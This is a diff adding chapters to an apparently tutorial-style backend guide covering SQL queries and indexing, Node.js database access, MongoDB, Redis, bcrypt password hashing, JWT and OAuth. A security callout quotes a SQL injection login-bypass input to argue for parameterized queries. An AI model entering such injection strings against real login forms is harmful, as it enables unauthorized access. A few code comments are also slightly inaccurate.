+  user_id    INTEGER NOT NULL REFERENCES users(id) ON DELETE CASCADE,
+  status     VARCHAR(20) DEFAULT 'pending'
+               CHECK (status IN ('pending', 'paid', 'shipped', 'delivered', 'cancelled')),
+  total      DECIMAL(10, 2) NOT NULL,
+  created_at TIMESTAMPTZ DEFAULT NOW()
+);
+
+-- Order Items (many-to-many: orders ↔ products)
+CREATE TABLE order_items (
+  id         SERIAL PRIMARY KEY,
+  order_id   INTEGER NOT NULL REFERENCES orders(id) ON DELETE CASCADE,
+  product_id INTEGER NOT NULL REFERENCES products(id),
+  quantity   INTEGER NOT NULL CHECK (quantity > 0),
+  unit_price DECIMAL(10, 2) NOT NULL  -- snapshot price at time of purchase
+);
+
+-- Indexes for common queries
+CREATE INDEX idx_orders_user_id ON orders(user_id);
+CREATE INDEX idx_order_items_order_id ON order_items(order_id);
+CREATE INDEX idx_users_email ON users(email);   -- critical for login</code></pre>
+    </div>
+
+    <h2>SQL Queries — From Basic to Advanced</h2>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">SQL</span>Essential SQL queries every backend dev must know</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-sql">-- ── BASIC CRUD ──────────────────────────────────────
+
+-- SELECT with filtering and ordering
+SELECT id, name, email FROM users
+WHERE role = 'user'
+  AND created_at > NOW() - INTERVAL '30 days'
+ORDER BY created_at DESC
+LIMIT 20 OFFSET 40;  -- Page 3 (0-indexed), 20 per page
+
+-- INSERT with returning the created row
+INSERT INTO products (name, price, stock)
+VALUES ('Wireless Headphones', 79.99, 100)
+RETURNING *;
+
+-- UPDATE with condition
+UPDATE products
+SET stock = stock - 1,
+    updated_at = NOW()
+WHERE id = 5 AND stock > 0
+RETURNING stock;  -- Return new stock value
+
+-- DELETE
+DELETE FROM orders WHERE status = 'cancelled' AND created_at < NOW() - INTERVAL '90 days';
+
+
+-- ── JOINS ───────────────────────────────────────────
+
+-- INNER JOIN: Get all orders with user info (only matching rows)
+SELECT 
+  o.id         AS order_id,
+  o.status,
+  o.total,
+  u.name       AS customer_name,
+  u.email      AS customer_email,
+  o.created_at
+FROM orders o
+INNER JOIN users u ON o.user_id = u.id
+WHERE o.status = 'paid'
+ORDER BY o.created_at DESC;
+
+-- LEFT JOIN: All users, even those with no orders
+SELECT 
+  u.name,
+  COUNT(o.id) AS order_count,
+  COALESCE(SUM(o.total), 0) AS total_spent
+FROM users u
+LEFT JOIN orders o ON u.id = o.user_id
+GROUP BY u.id, u.name
+ORDER BY total_spent DESC;
+
+
+-- ── AGGREGATIONS ──────────────────────────────────
+
+-- Revenue by month for the last 6 months
+SELECT
+  DATE_TRUNC('month', created_at) AS month,
+  COUNT(*)                         AS order_count,
+  SUM(total)                       AS revenue,
+  AVG(total)                       AS avg_order_value
+FROM orders
+WHERE status = 'paid'
+  AND created_at > NOW() - INTERVAL '6 months'
+GROUP BY DATE_TRUNC('month', created_at)
+ORDER BY month;
+
+
+-- ── SUBQUERIES & CTEs ─────────────────────────────
+
+-- CTE: Top 10 customers by lifetime value
+WITH customer_value AS (
+  SELECT
+    u.id,
+    u.name,
+    u.email,
+    SUM(o.total)  AS lifetime_value,
+    COUNT(o.id)   AS order_count
+  FROM users u
+  JOIN orders o ON u.id = o.user_id AND o.status = 'paid'
+  GROUP BY u.id, u.name, u.email
+)
+SELECT *
+FROM customer_value
+ORDER BY lifetime_value DESC
+LIMIT 10;
+
+-- Find users who've never placed an order (for re-engagement emails)
+SELECT id, name, email
+FROM users
+WHERE id NOT IN (
+  SELECT DISTINCT user_id FROM orders
+);
+-- More efficient alternative using NOT EXISTS:
+SELECT id, name, email
+FROM users u
+WHERE NOT EXISTS (
+  SELECT 1 FROM orders o WHERE o.user_id = u.id
+);
+
+
+-- ── TRANSACTIONS ──────────────────────────────────
+
+-- Transfer money between accounts (ACID critical)
+BEGIN;
+
+  UPDATE accounts SET balance = balance - 100 WHERE id = 1;
+  UPDATE accounts SET balance = balance + 100 WHERE id = 2;
+  
+  -- Check constraint: no negative balances
+  DO $$
+  BEGIN
+    IF (SELECT balance FROM accounts WHERE id = 1) < 0 THEN
+      RAISE EXCEPTION 'Insufficient funds';
+    END IF;
+  END $$;
+
+COMMIT;
+-- If anything fails between BEGIN and COMMIT, ROLLBACK happens automatically</code></pre>
+    </div>
+
+    <h2>Database Indexing — The #1 Performance Topic</h2>
+
+    <p>An index is a separate data structure (usually a B-tree) that lets the database find rows without scanning every single row.</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — Book Index</div>
+      <p>Finding "photosynthesis" in a 500-page biology book: scan every page (full table scan) vs. look it up in the index at the back (indexed lookup). The index takes extra space but saves enormous time.</p>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">SQL</span>Indexes — when, why, and how</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-sql">-- ── When to create indexes ──
+-- 1. Columns in WHERE clauses you query often
+-- 2. Columns used in JOIN conditions (foreign keys)
+-- 3. Columns in ORDER BY (avoid sort operations)
+-- 4. Columns with HIGH cardinality (many unique values)
+
+-- Single column index
+CREATE INDEX idx_orders_status ON orders(status);
+-- Query: WHERE status = 'shipped' → uses index
+
+-- Composite index (order matters! most selective first)
+CREATE INDEX idx_orders_user_status ON orders(user_id, status);
+-- Query: WHERE user_id = 5 AND status = 'paid' → uses index
+-- Query: WHERE user_id = 5 → uses index (leftmost prefix)
+-- Query: WHERE status = 'paid' → does NOT use this index
+
+-- Unique index (also enforces uniqueness constraint)
+CREATE UNIQUE INDEX idx_users_email ON users(email);
+
+-- Partial index (smaller, faster for specific queries)
+CREATE INDEX idx_active_orders ON orders(created_at)
+WHERE status NOT IN ('delivered', 'cancelled');
+-- Only indexes the rows that matter for "active order" queries
+
+-- Check if your query uses an index:
+EXPLAIN ANALYZE
+  SELECT * FROM orders WHERE user_id = 5 AND status = 'paid';
+-- Look for: "Index Scan" (good) vs "Seq Scan" (might be slow)
+-- Also look at: actual rows, actual time, loops
+
+-- ── Index Pitfalls ──
+-- 1. Too many indexes → slow writes (every INSERT/UPDATE/DELETE updates all indexes)
+-- 2. Low-cardinality columns → bad (e.g., a boolean column — only 2 values)
+-- 3. Never index columns rarely used in WHERE
+-- 4. Leading wildcards can't use indexes: LIKE '%smith' (bad)
+--    But: LIKE 'smith%' CAN use an index (good)</code></pre>
+    </div>
+
+    <h2>Using PostgreSQL from Node.js</h2>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Production-ready database module with pg</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// db.js — database connection pool
+const { Pool } = require('pg');
+
+const pool = new Pool({
+  connectionString: process.env.DATABASE_URL,
+  // Use a connection pool, not a single connection!
+  // Pool manages multiple connections for concurrent requests
+  max: 20,              // max connections in pool
+  idleTimeoutMillis: 30000,  // close idle connections after 30s
+  connectionTimeoutMillis: 2000,  // fail fast if can't connect
+});
+
+// Wrapper function for queries
+async function query(text, params) {
+  const start = Date.now();
+  const res = await pool.query(text, params);
+  const duration = Date.now() - start;
+  
+  console.log('Query executed', { text, duration, rows: res.rowCount });
+  return res;
+}
+
+// Transaction helper
+async function withTransaction(callback) {
+  const client = await pool.connect();
+  try {
+    await client.query('BEGIN');
+    const result = await callback(client);
+    await client.query('COMMIT');
+    return result;
+  } catch (error) {
+    await client.query('ROLLBACK');
+    throw error;
+  } finally {
+    client.release(); // ALWAYS release the client back to the pool
+  }
+}
+
+module.exports = { query, withTransaction };
+
+// ─────────────────────────────────────────
+// Usage in your routes
+// ─────────────────────────────────────────
+const db = require('./db');
+
+// !! ALWAYS use parameterized queries — prevents SQL injection !!
+app.get('/users/:id', async (req, res) => {
+  try {
+    // $1, $2, etc. are placeholders — NEVER string concatenate!
+    const result = await db.query(
+      'SELECT id, name, email FROM users WHERE id = $1',
+      [req.params.id]  // Values are passed separately
+    );
+    
+    if (result.rows.length === 0) {
+      return res.status(404).json({ error: 'User not found' });
+    }
+    
+    res.json({ data: result.rows[0] });
+  } catch (err) {
+    console.error('Database error:', err);
+    res.status(500).json({ error: 'Internal server error' });
+  }
+});
+
+// Using a transaction (e-commerce order flow)
+app.post('/orders', async (req, res) => {
+  try {
+    const order = await db.withTransaction(async (client) => {
+      // 1. Create the order
+      const { rows: [newOrder] } = await client.query(
+        `INSERT INTO orders (user_id, status, total) VALUES ($1, 'pending', $2) RETURNING *`,
+        [req.user.id, req.body.total]
+      );
+      
+      // 2. Add order items
+      for (const item of req.body.items) {
+        await client.query(
+          `INSERT INTO order_items (order_id, product_id, quantity, unit_price)
+           VALUES ($1, $2, $3, $4)`,
+          [newOrder.id, item.productId, item.quantity, item.price]
+        );
+        
+        // 3. Decrement stock (will fail if stock goes negative due to CHECK constraint)
+        await client.query(
+          `UPDATE products SET stock = stock - $1 WHERE id = $2 AND stock >= $1`,
+          [item.quantity, item.productId]
+        );
+      }
+      
+      return newOrder;
+    });
+    
+    res.status(201).json({ data: order });
+  } catch (err) {
+    res.status(500).json({ error: 'Order creation failed' });
+  }
+});</code></pre>
+    </div>
+
+    <div class="callout danger">
+      <div class="callout-title">🚨 SQL Injection — The #1 Security Risk</div>
+      <p>NEVER build SQL strings with user input: <code>WHERE email = '${req.body.email}'</code><br>
+      A hacker can input: <code>' OR '1'='1</code> and bypass authentication entirely.<br>
+      <strong>Always use parameterized queries</strong>: <code>WHERE email = $1</code></p>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Interviewers love database questions. Be ready for: <strong>N+1 query problem</strong> (fetching 100 users then making 100 separate queries for their posts — use JOINs or eager loading instead), <strong>index types</strong> (B-tree, Hash, GIN, GIST), <strong>ACID vs BASE</strong>, and designing a schema for common scenarios (Twitter, Uber, Netflix). Practice writing JOINs and GROUP BY queries under pressure.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(2)">← APIs & REST</button>
+    <button class="nav-btn primary" onclick="goTo(4)">NoSQL & Redis →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 4 — NOSQL & REDIS
+══════════════════════════════════════════ -->
+<div class="page" id="page-4">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 05</div>
+    <h1 class="page-title">NoSQL & Redis</h1>
+    <p class="page-desc">Not all data fits neatly into tables. NoSQL databases offer different trade-offs — flexibility, scale, speed. Learn when to use each, and why Redis is every backend engineer's secret weapon.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 25 min read</span>
+      <span class="meta-chip">🔶 Intermediate</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>SQL vs NoSQL — Not a Holy War</h2>
+
+    <p>The real question isn't "which is better?" — it's "which fits my data model and access patterns?"</p>
+
+    <table>
+      <thead>
+        <tr><th></th><th>SQL (Relational)</th><th>NoSQL (Non-Relational)</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><strong>Data structure</strong></td><td>Tables, rows, columns</td><td>Documents, key-value, graphs, columns</td></tr>
+        <tr><td><strong>Schema</strong></td><td>Strict (defined upfront)</td><td>Flexible (schema-less)</td></tr>
+        <tr><td><strong>Relationships</strong></td><td>JOINs, foreign keys</td><td>Embed or reference (manual)</td></tr>
+        <tr><td><strong>Scaling</strong></td><td>Vertical (harder to shard)</td><td>Horizontal (built for it)</td></tr>
+        <tr><td><strong>ACID</strong></td><td>Full ACID</td><td>Usually eventual consistency (BASE)</td></tr>
+        <tr><td><strong>Best for</strong></td><td>Financial data, complex queries, strong consistency</td><td>Flexible schemas, massive scale, real-time</td></tr>
+        <tr><td><strong>Examples</strong></td><td>PostgreSQL, MySQL, SQLite</td><td>MongoDB, Redis, Cassandra, DynamoDB</td></tr>
+      </tbody>
+    </table>
+
+    <h2>MongoDB — Document Database</h2>
+    <p>Stores data as <strong>JSON documents</strong> (actually BSON). Perfect when each record can have a different shape, or when you want to embed related data instead of JOINing.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>MongoDB with Mongoose — full CRUD</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const mongoose = require('mongoose');
+
+// ─── 1. Define Schema ───
+const userSchema = new mongoose.Schema({
+  name:     { type: String, required: true, trim: true },
+  email:    { type: String, required: true, unique: true, lowercase: true },
+  password: { type: String, required: true, select: false }, // never return by default
+  role:     { type: String, enum: ['user', 'admin'], default: 'user' },
+  
+  // Embed related data when it's always accessed together
+  address: {
+    street: String,
+    city:   String,
+    country: { type: String, default: 'US' },
+  },
+  
+  // Array of embedded documents
+  socialLinks: [{
+    platform: String,
+    url: String,
+  }],
+  
+}, {
+  timestamps: true,       // adds createdAt, updatedAt automatically
+  toJSON: { virtuals: true },
+});
+
+// Virtual field (not stored, computed on read)
+userSchema.virtual('displayName').get(function() {
+  return `${this.name} (${this.email})`;
+});
+
+// Pre-save hook (e.g., hash password before saving)
+userSchema.pre('save', async function(next) {
+  if (!this.isModified('password')) return next();
+  this.password = await bcrypt.hash(this.password, 12);
+  next();
+});
+
+const User = mongoose.model('User', userSchema);
+
+// ─── 2. CRUD Operations ───
+
+// Create
+const user = await User.create({
+  name: 'Alice',
+  email: 'alice@example.com',
+  password: 'secret123',
+});
+
+// Read with querying
+const users = await User
+  .find({ role: 'user' })           // Filter
+  .select('name email createdAt')   // Project (like SELECT columns)
+  .sort({ createdAt: -1 })          // Sort newest first
+  .limit(20)                        // Limit
+  .skip(20)                         // Offset (for page 2)
+  .lean();                          // Return plain JS object (faster, no Mongoose overhead)
+
+// Find one
+const alice = await User.findById(userId);
+const byEmail = await User.findOne({ email: 'alice@example.com' });
+
+// Update
+const updated = await User.findByIdAndUpdate(
+  userId,
+  { 
+    $set: { 'address.city': 'New York' },
+    $push: { socialLinks: { platform: 'twitter', url: 'https://twitter.com/alice' } }
+  },
+  { new: true, runValidators: true }  // new:true returns updated doc
+);
+
+// Delete
+await User.findByIdAndDelete(userId);
+
+// ─── 3. Aggregation Pipeline ───
+// Similar to SQL GROUP BY but more powerful
+const stats = await User.aggregate([
+  { $match: { role: 'user', createdAt: { $gte: new Date('2024-01-01') } } },
+  {
+    $group: {
+      _id: '$address.country',   // Group by country
+      count: { $sum: 1 },
+      avgAge: { $avg: '$age' },
+    }
+  },
+  { $sort: { count: -1 } },
+  { $limit: 10 },
+]);</code></pre>
+    </div>
+
+    <h2>Redis — The Swiss Army Knife</h2>
+
+    <p>Redis is an <strong>in-memory data structure store</strong>. It's blazing fast (microsecond latency) because everything lives in RAM. Use it for caching, sessions, rate limiting, pub/sub, queues, and leaderboards.</p>
+
+    <div class="card-grid">
+      <div class="card">
+        <div class="card-icon">⚡</div>
+        <div class="card-title">Caching</div>
+        <div class="card-body">Store expensive DB query results for 5 minutes. Cache miss → hit DB. Cache hit → instant response.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🔑</div>
+        <div class="card-title">Sessions</div>
+        <div class="card-body">Store user session data. Fast reads, TTL-based expiry, shared across multiple server instances.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🚦</div>
+        <div class="card-title">Rate Limiting</div>
+        <div class="card-body">Count requests per user per minute. Atomic increments make this race-condition safe.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">📊</div>
+        <div class="card-title">Leaderboards</div>
+        <div class="card-body">Sorted Sets let you maintain a top-100 leaderboard with O(log n) insert and retrieval.</div>
+      </div>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Redis — caching, rate limiting, sessions, pub/sub</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const { createClient } = require('redis');
+const client = createClient({ url: process.env.REDIS_URL });
+await client.connect();
+
+// ── 1. Basic Cache-Aside Pattern ──────────────────
+async function getUserById(userId) {
+  const cacheKey = `user:${userId}`;
+  
+  // 1. Check cache first
+  const cached = await client.get(cacheKey);
+  if (cached) {
+    console.log('🟢 Cache HIT');
+    return JSON.parse(cached);
+  }
+  
+  // 2. Cache miss — hit the database
+  console.log('🔴 Cache MISS');
+  const user = await db.query('SELECT * FROM users WHERE id = $1', [userId]);
+  
+  // 3. Store in cache with 1-hour TTL
+  await client.setEx(cacheKey, 3600, JSON.stringify(user.rows[0]));
+  
+  return user.rows[0];
+}
+
+// Invalidate cache when user updates
+async function updateUser(userId, data) {
+  await db.query('UPDATE users SET ... WHERE id = $1', [userId]);
+  await client.del(`user:${userId}`); // Remove stale cache
+}
+
+// ── 2. Rate Limiting ──────────────────────────────
+async function rateLimitMiddleware(req, res, next) {
+  const key = `ratelimit:${req.ip}`;
+  const limit = 100; // 100 requests
+  const window = 60;  // per 60 seconds
+  
+  // Atomic increment
+  const requests = await client.incr(key);
+  
+  if (requests === 1) {
+    // First request in window — set expiry
+    await client.expire(key, window);
+  }
+  
+  // Set headers so client knows their status
+  res.setHeader('X-RateLimit-Limit', limit);
+  res.setHeader('X-RateLimit-Remaining', Math.max(0, limit - requests));
+  
+  if (requests > limit) {
+    return res.status(429).json({ error: 'Too many requests. Try again in a minute.' });
+  }
+  
+  next();
+}
+
+// ── 3. Sorted Set Leaderboard ─────────────────────
+// Add/update a player's score
+await client.zAdd('game:leaderboard', { score: 9500, value: 'alice' });
+await client.zAdd('game:leaderboard', { score: 12000, value: 'bob' });
+await client.zAdd('game:leaderboard', { score: 8000, value: 'carol' });
+
+// Get top 10 (highest scores first)
+const top10 = await client.zRangeWithScores('game:leaderboard', 0, 9, { REV: true });
+// Returns: [{ value: 'bob', score: 12000 }, { value: 'alice', score: 9500 }, ...]
+
+// Get alice's rank
+const rank = await client.zRevRank('game:leaderboard', 'alice');
+// Returns: 1 (0-indexed, so she's 2nd place)
+
+// ── 4. Pub/Sub for Real-time Events ───────────────
+// Publisher (when something happens)
+await client.publish('notifications', JSON.stringify({
+  type: 'new_message',
+  userId: '123',
+  message: 'You have a new message!'
+}));
+
+// Subscriber (listening for events)
+const subscriber = client.duplicate();
+await subscriber.connect();
+
+await subscriber.subscribe('notifications', (message) => {
+  const event = JSON.parse(message);
+  // Push to WebSocket connection for this user
+  wsServer.sendToUser(event.userId, event);
+});</code></pre>
+    </div>
+
+    <h2>When to Use What?</h2>
+
+    <table>
+      <thead>
+        <tr><th>Use Case</th><th>Best Choice</th><th>Why</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>User accounts, financial data</td><td>PostgreSQL</td><td>ACID, complex queries, strong consistency</td></tr>
+        <tr><td>Product catalog (varied attributes)</td><td>MongoDB</td><td>Flexible schema, nested documents</td></tr>
+        <tr><td>Caching, sessions, rate limiting</td><td>Redis</td><td>In-memory speed, TTL, atomic ops</td></tr>
+        <tr><td>Search (full-text)</td><td>Elasticsearch</td><td>Inverted index, relevance scoring</td></tr>
+        <tr><td>Time-series data (metrics, logs)</td><td>InfluxDB / TimescaleDB</td><td>Optimized for time-ordered data</td></tr>
+        <tr><td>Social graph (followers, friends)</td><td>Neo4j</td><td>Graph traversal is native</td></tr>
+        <tr><td>IoT, analytics at massive scale</td><td>Cassandra / DynamoDB</td><td>Horizontally scalable, tunable consistency</td></tr>
+      </tbody>
+    </table>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>When asked "SQL or NoSQL?", never just pick one. Say: <em>"It depends on the access patterns and consistency requirements."</em> Then demonstrate you know both. Also know the <strong>CAP Theorem</strong>: in a distributed system, you can only guarantee 2 of 3: <strong>Consistency</strong> (every read gets the latest write), <strong>Availability</strong> (every request gets a response), <strong>Partition Tolerance</strong> (system works despite network failures). In practice, P is always required, so you choose between C and A.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(3)">← Databases & SQL</button>
+    <button class="nav-btn primary" onclick="goTo(5)">Auth, JWT & OAuth →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 5 — AUTH, JWT & OAUTH
+══════════════════════════════════════════ -->
+<div class="page" id="page-5">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 06</div>
+    <h1 class="page-title">Auth, JWT & OAuth</h1>
+    <p class="page-desc">Authentication is who you are. Authorization is what you're allowed to do. Getting this wrong is how companies get breached. Get this deeply right.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 35 min read</span>
+      <span class="meta-chip">🔴 Critical</span>
+      <span class="meta-chip">🔒 Security</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>Authentication vs Authorization</h2>
+
+    <div class="compare">
+      <div class="compare-col">
+        <div class="compare-title" style="color: var(--blue)">🔐 Authentication (AuthN)</div>
+        <ul class="compare-list">
+          <li><strong>Who are you?</strong></li>
+          <li>Verifying identity</li>
+          <li>Login with email + password</li>
+          <li>Checking a JWT token is valid</li>
+          <li>Results in: "This is Alice"</li>
+        </ul>
+      </div>
+      <div class="compare-col">
+        <div class="compare-title" style="color: var(--purple)">🛡️ Authorization (AuthZ)</div>
+        <ul class="compare-list">
+          <li><strong>What can you do?</strong></li>
+          <li>Checking permissions</li>
+          <li>Can Alice delete Bob's post?</li>
+          <li>Is Alice an admin?</li>
+          <li>Results in: "Yes/No, you may/may not"</li>
+        </ul>
+      </div>
+    </div>
+
+    <h2>Password Hashing — The Right Way</h2>
+    <p>Never store plain-text passwords. Never use MD5 or SHA1. Use bcrypt, argon2, or scrypt — algorithms designed specifically for passwords (intentionally slow to resist brute force).</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Password hashing with bcrypt</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const bcrypt = require('bcrypt');
+const SALT_ROUNDS = 12; // Higher = slower but more secure. 12 is a good balance.
+
+// ─── Registration ───
+app.post('/auth/register', async (req, res) => {
+  const { email, password, name } = req.body;
+  
+  // 1. Check if email already exists
+  const existing = await db.query('SELECT id FROM users WHERE email = $1', [email]);
+  if (existing.rows.length > 0) {
+    return res.status(409).json({ error: 'Email already registered' });
+    // 409 Conflict — the resource already exists
+  }
+  
+  // 2. Hash the password
+  // bcrypt adds a random salt automatically, preventing rainbow table attacks
+  const hash = await bcrypt.hash(password, SALT_ROUNDS);
+  // e.g. "$2b$12$LQv3c1yqBWVHxkd0LHAkCOYz6TtxMQJqhN8/LewYpfQN..."
+  
+  // 3. Store ONLY the hash — never the plain password
+  const result = await db.query(
+    'INSERT INTO users (email, name, password_hash) VALUES ($1, $2, $3) RETURNING id, email, name',
+    [email, name, hash]
+  );
+  
+  res.status(201).json({ user: result.rows[0] });
+});
+
+// ─── Login ───
+app.post('/auth/login', async (req, res) => {
+  const { email, password } = req.body;
+  
+  // 1. Find user
+  const result = await db.query(
+    'SELECT * FROM users WHERE email = $1',
+    [email]
+  );
+  const user = result.rows[0];
+  
+  // 2. Verify password — compare against hash
+  // bcrypt.compare is timing-safe (prevents timing attacks)
+  const isValid = user && await bcrypt.compare(password, user.password_hash);
+  
+  if (!isValid) {
+    // !! Don't say "email not found" vs "wrong password" — that's information leakage
+    return res.status(401).json({ error: 'Invalid email or password' });
+  }
+  
+  // 3. Generate a token (see JWT section below)
+  const token = generateToken(user);
+  
+  res.json({ token, user: { id: user.id, name: user.name, email: user.email } });
+});</code></pre>
+    </div>
+
+    <h2>JWT — JSON Web Tokens</h2>
+
+    <p>A JWT is a <strong>self-contained token</strong> that proves who you are. The server doesn't need to store sessions — it just validates the token's signature.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">Text</span>JWT structure — 3 parts separated by dots</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-text">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9    ← Header (base64)
+.
+eyJ1c2VySWQiOjEyMywibmFtZSI6IkFsaWNlIiwicm9sZSI6InVzZXIiLCJpYXQiOjE3...  ← Payload (base64)
+.
+SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c  ← Signature (HMAC-SHA256)
+
+Header decoded:  { "alg": "HS256", "typ": "JWT" }
+Payload decoded: { "userId": 123, "name": "Alice", "role": "user", "iat": 1700000000, "exp": 1700003600 }
+
+⚠️  The payload is BASE64 ENCODED, not encrypted — anyone can decode it!
+⚠️  NEVER put sensitive data (passwords, credit cards) in JWT payload.
+✅  The SIGNATURE is verified by the server — it proves the token wasn't tampered with.</code></pre>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>JWT — full implementation with refresh tokens</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const jwt = require('jsonwebtoken');
+
+const ACCESS_SECRET  = process.env.JWT_ACCESS_SECRET;   // e.g. 64-char random string
+const REFRESH_SECRET = process.env.JWT_REFRESH_SECRET;  // different secret!
+
+// ─── Generate tokens ───
+function generateTokens(user) {
+  // Access token: short-lived (15 minutes), used for API requests
+  const accessToken = jwt.sign(
+    { userId: user.id, role: user.role },  // Payload
+    ACCESS_SECRET,
+    { expiresIn: '15m' }
+  );
+  
+  // Refresh token: long-lived (7 days), used only to get new access tokens
+  const refreshToken = jwt.sign(
+    { userId: user.id },
+    REFRESH_SECRET,
+    { expiresIn: '7d' }
+  );
+  
+  return { accessToken, refreshToken };
+}
+
+// ─── Auth middleware (protect routes) ───
+function authenticate(req, res, next) {
+  const authHeader = req.headers['authorization'];
+  
+  // Expect: "Bearer eyJhbGci..."
+  if (!authHeader?.startsWith('Bearer ')) {
+    return res.status(401).json({ error: 'No token provided' });
+  }
+  
+  const token = authHeader.substring(7); // Remove "Bearer "
+  
+  try {
+    const decoded = jwt.verify(token, ACCESS_SECRET);
+    req.user = decoded;  // { userId, role, iat, exp }
+    next();
+  } catch (err) {
+    if (err.name === 'TokenExpiredError') {
+      return res.status(401).json({ error: 'Token expired', code: 'TOKEN_EXPIRED' });
+    }
+    return res.status(401).json({ error: 'Invalid token' });
+  }
+}
+
+// ─── Authorization middleware (check roles) ───
+function authorize(...roles) {
+  return (req, res, next) => {
+    if (!roles.includes(req.user.role)) {
+      return res.status(403).json({ error: 'Insufficient permissions' });
+    }
+    next();
+  };
+}
+
+// ─── Refresh token endpoint ───
+app.post('/auth/refresh', async (req, res) => {
+  const { refreshToken } = req.body;
+  
+  try {
+    const decoded = jwt.verify(refreshToken, REFRESH_SECRET);
+    
+    // Optionally: check refresh token is in whitelist (DB) for token revocation
+    const isValid = await db.query(
+      'SELECT id FROM refresh_tokens WHERE token = $1 AND user_id = $2',
+      [refreshToken, decoded.userId]
+    );
+    
+    if (!isValid.rows.length) {
+      return res.status(401).json({ error: 'Invalid refresh token' });
+    }
+    
+    const user = await db.query('SELECT * FROM users WHERE id = $1', [decoded.userId]);
+    const tokens = generateTokens(user.rows[0]);
+    
+    res.json(tokens);
+  } catch (err) {
+    res.status(401).json({ error: 'Invalid or expired refresh token' });
+  }
+});
+
+// ─── Using the middleware ───
+app.get('/profile', authenticate, (req, res) => {
+  // req.user is populated by authenticate middleware
+  res.json({ userId: req.user.userId });
+});
+
+app.delete('/users/:id', authenticate, authorize('admin'), async (req, res) => {
+  // Only admins can reach here
+  await db.query('DELETE FROM users WHERE id = $1', [req.params.id]);
+  res.status(204).send();
+});</code></pre>
+    </div>
+
+    <h2>OAuth 2.0 — "Login with Google"</h2>
+
+    <p>OAuth 2.0 lets users grant your app access to their data on another platform (Google, GitHub, Twitter) <strong>without giving you their password</strong>.</p>
+
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-content">
+          <div class="step-title">User clicks "Login with Google"</div>
+          <div class="step-body">Your app redirects to Google's auth page with your client_id, requested scopes, and a redirect_uri.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-content">
+          <div class="step-title">User consents on Google's page</div>
+          <div class="step-body">Google shows: "MyApp wants access to your name and email. Allow?"</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-content">
+          <div class="step-title">Google redirects back with a code</div>
+          <div class="step-body">Browser goes to your redirect_uri with a temporary authorization code: <code>/callback?code=abc123</code></div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-content">
+          <div class="step-title">Your server exchanges code for tokens</div>
+          <div class="step-body">Server POSTs to Google with the code + your client_secret → gets back an access_token and id_token.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-content">
+          <div class="step-title">Fetch user info & create/login user</div>
+          <div class="step-body">Use access_token to call Google's userinfo API. Get name, email, avatar. Create account or log in existing user. Issue your own JWT.</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>OAuth 2.0 Google login flow</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const passport = require('passport');
+const GoogleStrategy = require('passport-google-oauth20').Strategy;
+
+passport.use(new GoogleStrategy({
+  clientID:     process.env.GOOGLE_CLIENT_ID,
+  clientSecret: process.env.GOOGLE_CLIENT_SECRET,
+  callbackURL:  'https://myapp.com/auth/google/callback',
+  scope: ['profile', 'email'],
